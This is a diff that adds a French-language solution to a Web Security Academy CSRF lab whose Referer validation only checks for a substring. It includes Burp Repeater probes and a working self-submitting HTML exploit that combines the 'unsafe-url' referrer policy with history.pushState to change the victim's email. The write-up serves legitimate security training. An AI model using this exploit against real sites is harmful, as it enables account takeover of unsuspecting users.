@@ -559,3 +559,38 @@ To solve the lab, use your exploit server to host an HTML page that uses a CSRF 
 
 You can log in to your own account using the following credentials: `wiener:peter`
 #### Solution
+1. Login `wiener:peter`. Observer dans Burp : cookie `session` en `SameSite=None`. Attention : même `POST /login` exige un Referer qui contient le lab domain, sinon `400 "Invalid referer header"`. En Repeater, ajouter `Referer: https://<lab-id>.web-security-academy.net/login` pour pouvoir compléter la session.
+
+2. Caractériser la validation du Referer sur `POST /my-account/change-email`, en Repeater avec le cookie wiener :
+   - `Referer: https://evil.net/foo` : `400 "Invalid referer header"`.
+   - Referer supprimé : `400 "Invalid referer header"` (contrairement au lab précédent, l'absence est aussi rejetée).
+   - `Referer: https://evil.net/?<lab-id>.web-security-academy.net` : `302 Location: /my-account?id=wiener`, email changé.
+   La validation est bancale : `if lab_domain in referer`, sans regarder si c'est bien l'origine. On fait passer le lab-id en query string d'un autre domaine.
+
+3. Faire porter au navigateur de la victime un Referer qui contient le lab-id. Deux obstacles :
+   - La Referrer Policy par défaut des navigateurs modernes sur une requête cross-origin est `strict-origin-when-cross-origin` : seul le scheme+host+port est envoyé, pas le path ni la query. Il faut forcer `unsafe-url` pour que le Referer complet soit transmis.
+   - L'URL de l'exploit (`/exploit` sur l'exploit server) ne contient pas le lab-id. On utilise `history.pushState()` pour modifier l'URL affichée du document avant le submit, afin que le Referer transmis contienne la chaîne `/?<lab-id>...web-security-academy.net`.
+
+4. Exploit HTML à déposer sur l'exploit server (`responseBody`) :
+   ```html
+   <html>
+   <head>
+       <meta name="referrer" content="unsafe-url">
+   </head>
+   <body>
+       <script>
+           history.pushState("", "", "/?<lab-id>.web-security-academy.net");
+       </script>
+       <form action="https://<lab-id>.web-security-academy.net/my-account/change-email" method="POST">
+           <input type="hidden" name="email" value="pwned@attacker-exploit.net">
+       </form>
+       <script>
+           document.forms[0].submit();
+       </script>
+   </body>
+   </html>
+   ```
+
+5. Exploit server : `Store`, `View exploit` pour auto-test (email wiener change), puis `Deliver exploit to victim`.
+
+
